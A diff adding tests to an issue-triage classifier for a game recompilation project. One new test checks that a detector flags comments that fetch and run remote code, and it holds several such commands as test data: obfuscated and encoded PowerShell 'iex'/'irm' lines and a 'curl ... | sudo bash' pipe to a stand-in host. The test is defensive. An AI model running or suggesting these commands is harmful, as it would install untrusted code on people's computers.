@@ -83,6 +83,10 @@ def test_empty_and_game_requests():
 def test_log_wanted_only_from_bug_reports():
     assert classify.has_log(LAUNCHER)
     assert classify.has_log(FORM.format(ver="v0.1.7", log=LOG))
+    # #1045: the log pasted into the form's Log field as plain lines, no fence
+    pasted = "\n".join(f"[host] vk: line {i}" for i in range(5)) + "\nFATAL: rt_dispatch: no function at guest pc"
+    assert classify.has_log(FORM.format(ver="v0.1.21", log=pasted))
+    assert not classify.has_log(FORM.format(ver="v0.1.21", log="[host] one line only"))
     assert classify.wants_log("black screen", FORM.format(ver="v0.1.7", log="There are no logs"), {"bug"})
     assert not classify.wants_log("perf: stutter", "slow", set())  # a bare title, not the performance form
     assert not classify.wants_log("ultrawide", "please", {"enhancement"})
@@ -102,6 +106,14 @@ def test_known_errors_and_regressions():
     assert classify.known_error(92, ipi, "v0.1.7", SIGS).issue == 22
     assert classify.known_error(22, ipi, "v0.1.7", SIGS) is None
     assert classify.known_error(94, LAUNCHER, "v0.1.7", SIGS) is None
+
+
+def test_an_old_code_signature_ignores_the_release_the_form_names():
+    """#1219: "v0.1.25" in the form, a traceback with #29's spec.py line that only 0.1.4 and older have."""
+    tb = 'File "C:\\Recomp C\\mkw\\setup\\src\\sm86\\spec\\spec.py", line 249, in main\n'
+    tb += "    build(args.out, args.cache, args.cc.split(), args.crt)\nFileNotFoundError: [WinError 2]"
+    assert classify.known_error(1219, tb, "v0.1.25", SIGS).issue == 29
+    assert classify.known_error(1219, tb, None, SIGS).issue == 29
 
 
 def test_a_slow_split_screen_is_600_only_in_a_performance_report():
@@ -149,6 +161,12 @@ def test_replies_that_settle():
     assert classify.reply_decision("Thanks! This is the same as #36, fixed in v0.1.7") == ("fixed", "v0.1.7")
     assert classify.reply_decision("The missing flames are the same as #31, tracked there") == ("duplicate", 31)
     assert classify.reply_decision("Same signature as #22/#33/#34: the GPU faults") is None
+    # #1206 (10/12/2026): the online mod's session, closed by hand after the reply said it is not ours
+    assert classify.reply_decision("Thanks, but online play is not part of this project: report it to MKWMP.") == (
+        "not planned",
+        "",
+    )
+    assert classify.reply_decision("Online play is not supported yet") is None
     # #37: a reply that fixes part of another issue (#40) leaves this one open
     assert (
         classify.reply_decision("Same signature as #22.\n#40's second crash is a recompiler bug, fixed in v0.1.7.")
@@ -247,3 +265,18 @@ def test_a_prerelease_or_named_tag_does_not_stop_the_release_order():
     assert classify.vkey("nightly") == ()
     assert max(rel, key=classify.vkey) == "v0.1.18-rc1"
     assert not classify.behind("v0.1.17", rel)
+
+
+def test_a_command_that_fetches_and_runs_code_is_caught():
+    # #1222 (11/12/2026), another account's "fix" under a report; the domain is made up here
+    assert classify.remote_exec('Paste this:\n```powershell\niex (irm ("s{0}slab.{1}s" -f "y","sb"))\n```')
+    assert classify.remote_exec("irm https://fix.example/a.ps1 | iex")
+    assert classify.remote_exec("powershell -enc " + "SQBFAFgAIAAoAEkAUgBNACAAaAB0AHQAcABzADoALwAvAGUAeAA=")
+    assert classify.remote_exec("curl -fsSL https://fix.example/x.sh | sudo bash")
+
+
+def test_our_own_kind_of_commands_are_not():
+    assert not classify.remote_exec("journalctl -k -b -1 --no-pager > kernel.txt")
+    assert not classify.remote_exec("env | grep MKW_")
+    assert not classify.remote_exec("curl -LO https://github.com/adriadam10/mkw-recomp/releases/latest")
+    assert not classify.remote_exec("set temporal = off and MKW_SPARSE_IMAGES=0 in mkw.ini")
